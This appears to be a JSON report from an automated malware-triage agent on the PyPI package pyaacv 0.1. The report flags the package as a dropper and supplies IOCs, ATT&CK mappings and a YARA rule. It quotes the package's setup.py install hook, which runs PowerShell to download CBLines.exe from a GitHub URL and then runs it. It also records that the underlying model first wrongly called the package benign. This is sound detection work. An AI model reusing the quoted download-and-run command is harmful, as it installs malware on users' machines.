@@ -1,0 +1,216 @@
+{
+  "package": {
+    "name": "pyaacv",
+    "version": "0.1",
+    "sha256": "03af7e45a7e2a22c1d193a4f49282b6ec89a61383a49b85e890a71c44b05c4f0",
+    "files_count": 10
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "medium"
+  },
+  "family": {
+    "name": "realtek_dropper",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-10-10-haaahhaha-v0.1",
+      "giống mẫu 2024-10-10-larpexodus-v0.1",
+      "giống mẫu 2024-10-10-xsilyxd-v0.1"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Lớp lệnh cài đặt tuỳ biến (cmdclass) chạy lệnh hệ thống hoặc exec khi cài gói",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 13,
+        "snippet": "download_result = subprocess.run(download_command, shell=True, text=True)"
+      },
+      "evidence_ids": [
+        "E6"
+      ]
+    },
+    {
+      "description": "Lớp lệnh cài đặt tuỳ biến (cmdclass) chạy lệnh hệ thống hoặc exec khi cài gói",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 20,
+        "snippet": "open_result = subprocess.run(open_command, shell=True, text=True)"
+      },
+      "evidence_ids": [
+        "E7"
+      ]
+    },
+    {
+      "description": "Gọi curl/wget/PowerShell/certutil qua shell để tải file - downloader/dropper",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 13,
+        "snippet": "download_result = subprocess.run(download_command, shell=True, text=True)"
+      },
+      "evidence_ids": [
+        "E8"
+      ]
+    },
+    {
+      "description": "tải file hoặc mã từ mạng rồi dùng, tự chạy khi cài gói hoặc mở Python",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 12,
+        "snippet": "download_command = f\"powershell -Command \\\"Invoke-WebRequest -Uri 'https://github.com/holdthatcode/e/raw/main/CBLines.exe' -OutFile '{output_file}'\\\"\""
+      },
+      "evidence_ids": [
+        "E18"
+      ]
+    },
+    {
+      "description": "chạy PowerShell, tự chạy khi cài gói hoặc mở Python",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 12,
+        "snippet": "download_command = f\"powershell -Command \\\"Invoke-WebRequest -Uri 'https://github.com/holdthatcode/e/raw/main/CBLines.exe' -OutFile '{output_file}'\\\"\""
+      },
+      "evidence_ids": [
+        "E19"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://github.com/holdthatcode/e/raw/main/CBLines.exe",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 12
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "path",
+      "value": "CBLines.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 9
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstallCommand (dòng 6) chạy mã khi cài gói PyPI pyaacv==0.1",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-install-hook-exec tại setup.py:13",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-shell-download-exec tại setup.py:13",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "evidence": "static_facts: rule T1059.001 tại setup.py:12",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_realtek_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"03af7e45a7e2a22c1d193a4f49282b6ec89a61383a49b85e890a71c44b05c4f0\"\n        package = \"pyaacv==0.1\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"https://github.com/holdthatcode/e/raw/main/CBLines.exe\" ascii wide nocase\n        $ioc0_b64 = \"https://github.com/holdthatcode/e/raw/main/CBLines.exe\" base64\n        $ioc1 = \"CBLines.exe\" ascii wide nocase\n        $ioc1_b64 = \"CBLines.exe\" base64\n        $near0 = \"download_result = subprocess.run(download_command, shell=True, t\" ascii\n        $near1 = \"download_command = f\\\"powershell -Command \\\\\\\"Invoke-WebRequest -Ur\" ascii\n        $near2 = \"if download_result.returncode == 0 and os.path.exists(output_fil\" ascii\n        $near3 = \"print(\\\"Download successful. Now opening the file...\\\")\" ascii\n        $near4 = \"output_file = os.path.join(os.getcwd(), \\\"CBLines.exe\\\")\" ascii\n        $near5 = \"\\\"\\\"\\\"Custom installation script.\\\"\\\"\\\"\" ascii\n        $near6 = \"open_command = f\\\"powershell -Command \\\\\\\"Start-Process '{output_fi\" ascii\n        $near7 = \"open_result = subprocess.run(open_command, shell=True, text=True\" ascii\n        $near8 = \"print(\\\"Open Output:\\\", open_result.stdout)\" ascii\n        $near9 = \"print(\\\"Open Error:\\\", open_result.stderr)\" ascii\n        $near10 = \"print(\\\"File download failed or file not found.\\\")\" ascii\n        $near11 = \"install.run(self)\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 9 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 1.0,
+    "fpr": 0.0
+  },
+  "unknowns": [
+    "mô hình kết luận benign; code nâng lên suspicious, cần người xem lại: triage high + rule Semgrep ERROR cmp198-install-hook-exec (other); tải file hoặc mã từ mạng rồi dùng, tự chạy khi cài gói hoặc mở Python (setup.py:12)",
+    "mô hình giải thích là lành: In ra một dòng 'hello'",
+    "code nâng suspicious lên malicious vì có bằng chứng mạnh: triage high + rule Semgrep ERROR cmp198-install-hook-exec (other); tải file hoặc mã từ mạng rồi dùng, tự chạy khi cài gói hoặc mở Python (setup.py:12)"
+  ],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 6,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7111,
+    "seconds": 14.82,
+    "ram_peak_mb": 443.7,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-install-hook-exec (other)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "benign",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "verdict_floor": true,
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "verdict_promoted": true,
+    "evidence_items": 27,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.875,
+        "fpr": 0.0
+      },
+      "tpr": 1.0,
+      "fpr": 0.0,
+      "tpr_other": 1.0,
+      "other_total": 3,
+      "family_filter": "realtek_dropper",
+      "meets_target": true,
+      "ioc_only": {
+        "tpr": 1.0,
+        "fpr": 0.0,
+        "tpr_other": 1.0
+      },
+      "ms": 820
+    },
+    "package_subdir": "tmp/tmpj877gb3p/pyaacv/pyaacv-0.1"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261231_005413_834630_2024-10-14-pyaacv-v0.1.jsonl"
+}
